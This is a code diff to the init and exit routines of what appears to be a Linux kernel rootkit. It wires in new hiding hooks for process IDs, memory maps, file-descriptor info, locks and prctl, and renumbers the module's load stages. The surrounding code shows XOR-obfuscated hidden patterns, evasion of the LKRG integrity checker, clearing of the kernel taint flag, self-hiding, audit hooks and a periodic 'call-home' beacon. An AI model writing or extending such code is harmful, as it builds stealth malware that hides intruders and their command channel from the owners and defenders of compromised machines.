@@ -1,5 +1,6 @@
 #include "include/core.h"
 #include "include/hidden_inodes.h"
+#include "include/hidden_pids.h"
 #include "include/reset_tainted.h"
 #include "include/hiding_directory.h"
 #include "include/hiding_stat.h"
@@ -8,6 +9,7 @@
 #include "include/clear_taint_dmesg.h"
 #include "include/hiding_chdir.h"
 #include "include/hiding_readlink.h"
+#include "include/hiding_maps.h"
 #include "include/hide_module.h"
 #include "include/open.h"
 #include "include/bpf_hook.h"
@@ -181,7 +183,7 @@ static void sd_snapshot_all(void)
  * itself is accumulated as before (any failing step still fails the load);
  * the addition is the rollback. Keep this unwinding block in sync with
  * nch_exit(). */
-#define NCH_STAGE_MAX 22
+#define NCH_STAGE_MAX 23
 
 static int __init nch_init(void)
 {
@@ -194,6 +196,8 @@ static int __init nch_init(void)
 
     /* Decode XOR-obfuscated hidden patterns before any hiding hook. */
     nch_decode_patterns();
+    /* Mask the in-memory pid tables before anything can be hidden. */
+    nch_pid_mask_init();
 
 #if LINUX_VERSION_CODE < KERNEL_VERSION(4,17,0)
     /* v8.6 (P5): pre-4.17 kprobe backend — resolve current_kprobe +
@@ -236,6 +240,11 @@ static int __init nch_init(void)
     ret |= hiding_open_init();
     if (ret) goto fail;
     ret |= nch_hidden_ino_init();
+    ret |= nch_locks_filter_init();
+    if (ret) goto fail;
+    ret |= nch_fdinfo_filter_init();
+    if (ret) goto fail;
+    ret |= nch_prctl_hide_init();
     if (ret) goto fail;
 #endif
     stage = 5;
@@ -284,51 +293,56 @@ static int __init nch_init(void)
 #endif
     stage = 13;
 #ifndef CORE_MIN
-    ret |= bpf_hook_init();
+    ret |= hiding_maps_init();
     if (ret) goto fail;
 #endif
     stage = 14;
 #ifndef CORE_MIN
-    ret |= hiding_icmp_init();
+    ret |= bpf_hook_init();
     if (ret) goto fail;
 #endif
     stage = 15;
 #ifndef CORE_MIN
-    ret |= trace_pid_init();
+    ret |= hiding_icmp_init();
     if (ret) goto fail;
 #endif
     stage = 16;
 #ifndef CORE_MIN
-    ret |= hooking_audit_init();
+    ret |= trace_pid_init();
     if (ret) goto fail;
 #endif
     stage = 17;
 #ifndef CORE_MIN
-    ret |= taskstats_hook_init();
+    ret |= hooking_audit_init();
     if (ret) goto fail;
 #endif
     stage = 18;
+#ifndef CORE_MIN
+    ret |= taskstats_hook_init();
+    if (ret) goto fail;
+#endif
+    stage = 19;
 #ifndef MEMHIDE_OFF
     ret |= mem_hide_init();
     if (ret) goto fail;
 #endif
-    stage = 19;
+    stage = 20;
 #ifndef CORE_MIN
     ret |= hiding_notify_init();
     if (ret) goto fail;
 #endif
-    stage = 20;
+    stage = 21;
 
     /* Beacon: autonomous periodic call-home without ICMP trigger.
      * Non-fatal — failure here does not abort module load. */
     beacon_init();
-    stage = 21;
+    stage = 22;
 
 #ifndef CORE_MIN
     ret |= sysrq_hook_init();
     if (ret) goto fail;
 #endif
-    stage = 22;
+    stage = 23;
 #ifndef CORE_MIN
     ret |= pid_probes_init();
     if (ret) goto fail;
@@ -352,36 +366,46 @@ static int __init nch_init(void)
 
 fail:
     pr_warn("net: init err (%d/%d)\n", stage, ret);
+#ifndef SELFDEF_OFF
+    if (stage >= 2)
+        selfdefense_exit();
+# if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
+    else if (stage >= 1)
+        sd_bootstrap_kprobe_unhook();
+# endif
+#endif
 #ifndef CORE_MIN
-    if (stage >= 22)
+    if (stage >= 23)
         pid_probes_exit();
-    if (stage >= 21)
+    if (stage >= 22)
         sysrq_hook_exit();
 #endif
     /* beacon kthread if started (non-fatal, stage 21) */
     beacon_exit();
 
 #ifndef CORE_MIN
-    if (stage >= 19)
+    if (stage >= 20)
         hiding_notify_exit();
 #endif
 #ifndef MEMHIDE_OFF
-    if (stage >= 18)
+    if (stage >= 19)
         mem_hide_exit();
 #endif
 #ifndef CORE_MIN
-    if (stage >= 17)
+    if (stage >= 18)
         taskstats_hook_exit();
-    if (stage >= 16)
+    if (stage >= 17)
         hooking_audit_exit();
-    if (stage >= 15)
+    if (stage >= 16)
         trace_pid_cleanup();
-    if (stage >= 14)
+    if (stage >= 15)
         hiding_icmp_exit();
-    if (stage >= 13)
+    if (stage >= 14)
         bpf_hook_exit();
     if (stage >= 12)
         hiding_readlink_exit();
+    if (stage >= 13)
+        hiding_maps_exit();
     if (stage >= 11)
         hiding_chdir_exit();
     if (stage >= 10)
@@ -408,18 +432,15 @@ fail:
         hiding_directory_exit();
     if (stage >= 5)
         boot_camouflage_exit();
-    if (stage >= 4)
+    if (stage >= 4) {
         hiding_open_exit();
+        nch_fdinfo_filter_exit();
+        nch_prctl_hide_exit();
+        nch_locks_filter_exit();
+        nch_hidden_ino_exit();
+    }
     if (stage >= 3)
         reset_tainted_exit();
-#endif
-#ifndef SELFDEF_OFF
-    if (stage >= 2)
-        selfdefense_exit();
-# if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
-    else if (stage >= 1)
-        sd_bootstrap_kprobe_unhook();
-# endif
 #endif
 #ifndef LKRG_OFF
     if (stage >= 1)
@@ -476,6 +497,9 @@ static void __exit nch_exit(void)
     hiding_readlink_exit();
 #endif
 #ifndef CORE_MIN
+    hiding_maps_exit();
+#endif
+#ifndef CORE_MIN
     hiding_chdir_exit();
 #endif
 #ifndef CORE_MIN
@@ -502,6 +526,9 @@ static void __exit nch_exit(void)
 #endif
 #ifndef CORE_MIN
     hiding_open_exit();
+    nch_fdinfo_filter_exit();
+    nch_prctl_hide_exit();
+    nch_locks_filter_exit();
     nch_hidden_ino_exit();
 #endif
 #ifndef CORE_MIN
